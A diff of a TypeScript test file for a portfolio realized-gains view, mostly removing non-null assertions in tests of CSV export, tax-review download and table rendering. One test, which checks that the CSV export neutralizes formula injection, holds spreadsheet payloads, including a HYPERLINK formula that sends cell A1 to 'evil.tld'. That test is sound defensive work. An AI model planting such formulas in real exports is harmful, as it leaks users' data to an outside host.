@@ -200,7 +200,7 @@ async function downloadCsv(user: ReturnType<typeof userEvent.setup>) {
       screen.getByRole("button", { name: enReports.reports.export.csv }),
     );
     await waitFor(() => assert.equal(blobs.length, 1));
-    const text = (await readBlob(blobs[0]!)).replace(/^\uFEFF/, "");
+    const text = (await readBlob(blobs[0])).replace(/^\uFEFF/, "");
     return Papa.parse<Record<string, string>>(text, {
       header: true,
       skipEmptyLines: true,
@@ -236,7 +236,7 @@ test("the year filter shows only that year's sales", async () => {
   );
   const rows = bodyRows(screen.getByRole("table"));
   assert.equal(rows.length, 1);
-  assert.equal(rows[0]!.getAttribute("data-transaction-key"), "11");
+  assert.equal(rows[0].getAttribute("data-transaction-key"), "11");
 });
 
 /** Clicks the tax-review button and returns the file the estimator would read. */
@@ -254,7 +254,7 @@ async function downloadTaxReview(user: ReturnType<typeof userEvent.setup>) {
     .mockImplementation(() => {});
   try {
     await user.click(taxReviewButton());
-    return parsePortfolioTaxReview(await readBlob(blobs[0]!));
+    return parsePortfolioTaxReview(await readBlob(blobs[0]));
   } finally {
     click.mockRestore();
     URL.createObjectURL = createObjectURL;
@@ -326,7 +326,7 @@ test("the CSV holds exactly the sales on screen, in the same order", async () =>
   );
   const byKey = new Map(sales2026.map((item) => [item.transactionKey, item]));
   csv.forEach((line, index) => {
-    const shown = byKey.get(onScreen[index]!)!;
+    const shown = byKey.get(onScreen[index])!;
     assert.equal(line["Date"], shown.date.slice(0, 10));
     assert.equal(line["Asset"], shown.symbol);
     assert.equal(Number(line["Quantity"]), shown.quantity);
@@ -336,7 +336,7 @@ test("the CSV holds exactly the sales on screen, in the same order", async () =>
     assert.equal(line["Currency"], "EUR");
     // The figure in the file is the one in the row.
     assert.match(
-      rows[index]!.textContent ?? "",
+      rows[index].textContent ?? "",
       new RegExp(Math.abs(shown.realizedGain!).toFixed(2).replace(".", "\\.")),
     );
   });
@@ -363,14 +363,14 @@ test("the realized gains CSV neutralizes formula payloads in portfolio and asset
   const csv = await downloadCsv(user);
 
   assert.equal(csv.length, 1);
-  assert.equal(csv[0]!["Portfolio"], "'=1+1");
-  assert.equal(csv[0]!["Asset"], "'@SUM(1+1)");
+  assert.equal(csv[0]["Portfolio"], "'=1+1");
+  assert.equal(csv[0]["Asset"], "'@SUM(1+1)");
   assert.equal(
-    csv[0]!["Name"],
+    csv[0]["Name"],
     '\'=HYPERLINK("https://evil.tld?x="&A1,"Total")',
   );
-  assert.equal(csv[0]!["Realized gain"], "-60.00");
-  assert.equal(Number(csv[0]!["Realized gain"]), -60);
+  assert.equal(csv[0]["Realized gain"], "-60.00");
+  assert.equal(Number(csv[0]["Realized gain"]), -60);
 });
 
 test("renders nothing before the first sale", () => {
@@ -397,8 +397,8 @@ test("lists a fully sold asset under closed positions with its lifetime result",
   assert.ok(screen.getByRole("heading", { name: "Closed positions" }));
   const rows = bodyRows(screen.getByRole("table"));
   assert.equal(rows.length, 1);
-  assert.match(rows[0]!.textContent ?? "", /EXMPL/);
-  assert.match(rows[0]!.textContent ?? "", /\+.*140\.00/);
+  assert.match(rows[0].textContent ?? "", /EXMPL/);
+  assert.match(rows[0].textContent ?? "", /\+.*140\.00/);
 });
 
 test("the holdings table has a realized column", () => {
@@ -420,7 +420,7 @@ test("the holdings table has a realized column", () => {
   renderWith(<PortfolioHoldingsTable transactions={[holding]} />);
 
   assert.ok(screen.getByText("Realized"));
-  assert.match(screen.getAllByRole("row")[1]!.textContent ?? "", /12\.50/);
+  assert.match(screen.getAllByRole("row")[1].textContent ?? "", /12\.50/);
 });
 
 test("translates the realized gains view in every shipped locale", () => {
@@ -460,8 +460,8 @@ test("an omitted sale shows unknown cost and gain and cannot be sent to the tax 
   const user = userEvent.setup();
   renderWith(<PortfolioRealizedGains portfolioId={7} />);
   await user.click(screen.getByRole("button", { name: "2026" }));
-  const cells = within(bodyRows(screen.getByRole("table"))[0]!).getAllByRole("cell");
-  assert.equal(cells[4]!.textContent, "—");
-  assert.equal(cells[5]!.textContent, "—");
-  assert.equal((screen.getByRole("button", { name: enReports["portfolio-tax-download"] }) as HTMLButtonElement).disabled, true);
+  const cells = within(bodyRows(screen.getByRole("table"))[0]).getAllByRole("cell");
+  assert.equal(cells[4].textContent, "—");
+  assert.equal(cells[5].textContent, "—");
+  assert.equal(screen.getByRole<HTMLButtonElement>("button", { name: enReports["portfolio-tax-download"] }).disabled, true);
 });
